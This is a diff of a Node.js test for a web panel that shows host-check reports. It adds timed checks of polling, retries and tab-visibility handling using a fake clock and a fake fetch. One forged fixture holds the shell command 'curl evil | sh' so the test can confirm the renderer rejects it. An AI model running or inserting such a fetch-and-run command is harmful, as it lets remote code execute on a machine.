@@ -1,4 +1,4 @@
-const assert=require('node:assert/strict'),vm=require('node:vm');let input='';process.stdin.on('data',x=>input+=x);process.stdin.on('end',()=>{
+const assert=require('node:assert/strict'),vm=require('node:vm');let input='';process.stdin.on('data',x=>input+=x);process.stdin.on('end',async()=>{
  const {code,repaired,attacked,beacon,clean,rooted,uncertain,pending,exposed}=JSON.parse(input);
  function element(tag=''){const n={tag,textContent:'',children:[],dataset:{},open:false,className:'',append(...x){this.children.push(...x);},replaceChildren(...x){this.children=x;}};Object.defineProperty(n,'innerHTML',{set(){throw Error('unsafe HTML sink')}});return n;}
  // No fetch in this context: the loader stays idle and only the renderer runs.
@@ -74,5 +74,67 @@ const assert=require('node:assert/strict'),vm=require('node:vm');let input='';pr
   {...beacon,incidents:[{}]},{...beacon,incidents:attacked.incidents.map(i=>({...i,weakness:'safe'}))},{...beacon,incidents:attacked.incidents.map(i=>({...i,weakness_text:null}))},{...beacon,incidents:attacked.incidents.map(i=>({...i,stage:'won'}))},{...beacon,incidents:attacked.incidents.map(i=>({...i,stage_text:null}))},{...beacon,more_incidents:-1},{...rooted,incidents:attacked.incidents},
   {...rooted,root_report:'curl evil | sh'},{...rooted,checks:beacon.checks}];
  for(const bad of forged){const [out,chip]=render(bad);assert.match(text(out),/could not be read/);assert.equal(chip.dataset.verdict,'gaps');assert.doesNotMatch(text(out),/BEACON_COMB/);}
+ // A pending reply, a failed read and a completed report have different deadlines.
+ // Advance the clock across them without relying on real browser timer throttling.
+ async function scheduleChecks(hideTab) {
+   const view={hidden:false}, report=element(), chip=element(), timers=new Map(), reads=[];
+   const nodes={'findings-workbench':{getAttribute:()=>'true',querySelectorAll(){}},
+     'workspace-findings':view,'fw-host-checks-body':report,'fw-host-checks-state':chip};
+   let now=100000, id=0, visibility, workspace, reply=pending;
+   const doc={hidden:false,createElement:element,getElementById:key=>nodes[key],
+     addEventListener(event,fn){if(event==='visibilitychange')visibility=fn;}};
+   class Clock extends Date {static now(){return now;}}
+   const browser={document:doc,AbortController,Date:Clock,performance:{now:()=>now},
+     MutationObserver:class {constructor(fn){workspace=fn;}observe(target){assert.equal(target,view);}},
+     setTimeout(fn,ms){timers.set(++id,{fn,due:now+ms});return id;},
+     clearTimeout:key=>timers.delete(key),
+     async fetch(url,options){
+       reads.push([url,options.method,now]);
+       if(reply==='error')throw Error('fixture offline');
+       return {ok:true,status:reply===403?403:200,text:async()=>JSON.stringify(reply)};
+     }};
+   const hide=value=>{if(hideTab){doc.hidden=value;visibility();}else{view.hidden=value;workspace();}};
+   async function advance(ms){
+     now+=ms;
+     for(const [key,job] of [...timers])if(job.due<=now){timers.delete(key);job.fn();}
+     await new Promise(setImmediate);
+   }
+   vm.runInNewContext(code,browser);
+   await advance(0);
+   assert.equal(chip.textContent,'Reading');
+   hide(true);
+   await advance(4000);
+   assert.equal(reads.length,1);
+   reply=beacon;
+   hide(false);hide(false);
+   await advance(0);
+   assert.equal(chip.textContent,'Review','overdue pending report must resume once on return');
+   assert.match(text(report),/BEACON_COMB/);
+   assert.equal(timers.size,1);
+   hide(true);
+   assert.equal(timers.size,0);
+   await advance(59999);
+   hide(false);
+   assert.equal(reads.length,2,'keep original minute deadline across short absences');
+   reply='error';
+   await advance(1);
+   assert.equal(chip.textContent,'Unavailable');
+   // Forty returns in one minute of failed service. Only two retries are due.
+   for(let i=1;i<=40;i++){
+     await advance(1000);
+     hide(true);
+     await advance(500);
+     if(i===40)reply=403;
+     hide(false);
+     await advance(0);
+     assert.equal(reads.length,3+Math.floor(i/20),'respect the 30 second retry delay');
+   }
+   assert.equal(chip.textContent,'Local HUD only');
+   hide(true);await advance(60000);hide(false);await advance(0);
+   assert.deepEqual(reads,[100000,104000,164000,194000,224000].map(t=>['/api/host-checks','GET',t]));
+   assert.equal(timers.size,0,'refused reads stay stopped');
+ }
+ await scheduleChecks(false);
+ await scheduleChecks(true);
  console.log('host checks panel passed');
 }).on('error',e=>{console.error(e);process.exitCode=1;});
